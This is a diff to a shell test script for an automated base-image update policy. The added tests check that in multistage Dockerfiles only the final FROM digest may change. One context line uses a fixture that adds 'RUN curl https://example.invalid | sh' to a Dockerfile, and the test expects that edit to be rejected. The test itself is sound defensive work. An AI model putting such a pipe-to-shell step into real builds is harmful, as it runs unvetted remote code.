@@ -1317,6 +1317,11 @@ assert_base_image not 'missing base image proof' 'del(.pin_proof)' 'base image p
 assert_base_image not 'extra file edited' '.files += [{filename: "AGENTS.md", status: "modified", additions: 1, deletions: 0}]' 'outside the standing policy'
 assert_base_image not 'upstreamVersion changed' ".contents[\"CloudronManifest.json\"].head = \"$(b64 '{"id":"io.example.app","version":"0.1.44","upstreamVersion":"3.39.114","changelog":"file://CHANGELOG"}')\"" 'only the package version'
 assert_base_image not 'extra Dockerfile edit' "$(bi_dockerfile_head "${BI_HEAD_DOCKERFILE}"$'RUN curl https://example.invalid | sh\n')" 'beyond the proven secondary image pin'
+BI_MS_BASE="FROM cloudron/base:6.0.1@${SD_OLD} AS builder"$'\n'"FROM cloudron/base:6.0.1@${SD_OLD}"$'\n'
+BI_MS_BUILDER="FROM cloudron/base:6.0.2@${BI_DIGEST} AS builder"$'\n'"FROM cloudron/base:6.0.1@${SD_OLD}"$'\n'
+BI_MS_FINAL="FROM cloudron/base:6.0.1@${SD_OLD} AS builder"$'\n'"FROM cloudron/base:6.0.2@${BI_DIGEST}"$'\n'
+assert_base_image not 'builder stage changed, final FROM untouched' ".contents.Dockerfile.base = \"$(b64 "$BI_MS_BASE")\" | $(bi_dockerfile_head "$BI_MS_BUILDER")" 'only the final FROM may change'
+assert_base_image routine 'final stage FROM changed in multistage file' ".contents.Dockerfile.base = \"$(b64 "$BI_MS_BASE")\" | $(bi_dockerfile_head "$BI_MS_FINAL")"
 assert_base_image not 'changelog missing' 'del(.files[0])' 'a changelog entry is required'
 
 # GH#38013: SHA policies require a fresh signed mode and repository. A commit
